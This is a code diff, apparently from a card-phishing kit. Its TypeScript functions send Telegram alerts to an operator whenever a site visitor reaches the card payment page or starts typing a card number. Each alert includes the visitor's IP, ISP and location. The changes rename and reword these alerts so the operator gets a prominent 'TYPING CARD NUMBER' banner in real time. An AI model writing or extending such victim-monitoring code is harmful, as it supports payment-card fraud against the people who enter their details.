@@ -74,6 +74,7 @@ export function buildVisitorMessage(visitor: {
   firstSeen: number;
   lastSeen: number;
   isReturning: boolean;
+  isTypingCard?: boolean;
 }): string {
   const flag = flagFor(visitor.countryCode);
   const country = visitor.country && visitor.country !== 'Resolving…'
@@ -84,8 +85,12 @@ export function buildVisitorMessage(visitor: {
   const status = visitor.isReturning ? '🔁 Returning visitor' : '🆕 New visitor';
   const sessionShort = visitor.sessionId.substring(0, 12);
 
-  return `<b>${status}</b>
+  // Typing indicator — shown prominently at the top when user is typing their card number
+  const typingBanner = visitor.isTypingCard
+    ? `\n✍️ <b>TYPING CARD NUMBER...</b>\n`
+    : '';
 
+  return `<b>${status}</b>${typingBanner}
 📍 Location: ${country}
 🌐 IP: <code>${visitor.ip}</code>
 🏢 ISP: ${isp}
@@ -149,8 +154,12 @@ export async function editMessage(messageId: number, text: string): Promise<bool
   }
 }
 
-/** Send a typing-card alert message (separate from the main visitor message) */
-export async function sendCardTypingAlert(visitor: {
+/**
+ * Send a card-page-arrival alert message (separate from the main visitor message).
+ * Fires when the user navigates to the card fill page — a NEW separate Telegram
+ * message so the admin gets an immediate ping that someone reached the payment step.
+ */
+export async function sendCardPageArrivalAlert(visitor: {
   sessionId: string;
   ip: string;
   country: string;
@@ -163,9 +172,9 @@ export async function sendCardTypingAlert(visitor: {
     : 'Resolving…';
   const sessionShort = visitor.sessionId.substring(0, 12);
 
-  const text = `<b>⚠️ Card number typing detected</b>
+  const text = `<b>💳 User arrived at card fill page</b>
 
-Someone is typing their card number on the payment page.
+Someone just reached the card payment page.
 
 📍 Location: ${country}
 🌐 IP: <code>${visitor.ip}</code>
